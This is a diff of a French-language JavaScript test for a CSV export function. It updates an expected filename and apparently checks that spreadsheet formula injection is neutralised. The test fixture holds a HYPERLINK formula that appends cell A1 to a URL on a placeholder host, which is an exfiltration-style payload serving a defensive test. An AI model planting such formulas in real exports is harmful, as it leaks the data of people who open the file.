@@ -35,7 +35,8 @@ const lireBlob = (E, b) => new Promise((res, rej) => { const r = new E.w.FileRea
     S.valeurs.set(cleValeurTableau(99999, ${JSON.stringify(dossier)}, 'c1'), { valeur: '=HYPERLINK("https://exemple.invalid/?"&A1,"clic")' }); S.valeurs.set(cleValeurTableau(99999, ${JSON.stringify(dossier)}, 'c2'), { valeur: '-12,50' });`);
   n = A.fichiers.length; I('exporterCSV(window.__T)'); await sleep(100);
   const f2 = A.fichiers.slice(n).find(f => f.type === 'csv'), t2 = f2 ? await lireBlob(A, f2.blob) : '';
-  verifier(f2 && f2.nom === 'Essai_ tableau.csv' && t2.startsWith('﻿"\'=1+1";"Montant"\r\n"\'=HYPERLINK(""https://exemple.invalid/?""&A1,""clic"")";"-12,50"'), 'exporterCSV (tableau de travail) : en-tête et valeur neutralisés, montant intact, nom de fichier nettoyé', JSON.stringify(t2).slice(0, 300));
+  // P98 (alpha 0.73.13) : le CSV d'un tableau de travail porte le même nom que son export Excel (nomDeFichier) : « Essai_tableau.csv » (avant : « Essai_ tableau.csv »)
+  verifier(f2 && f2.nom === 'Essai_tableau.csv' && t2.startsWith('﻿"\'=1+1";"Montant"\r\n"\'=HYPERLINK(""https://exemple.invalid/?""&A1,""clic"")";"-12,50"'), 'exporterCSV (tableau de travail) : en-tête et valeur neutralisés, montant intact, nom de fichier nettoyé', JSON.stringify(t2).slice(0, 300));
   verifier(!/cell = v =>/.test(js) && (js.match(/replace\(\/"\/g, '""'\)/g) || []).length === 1, 'plus aucune autre fonction de cellule CSV dans le widget');
 
   // ===================================================================
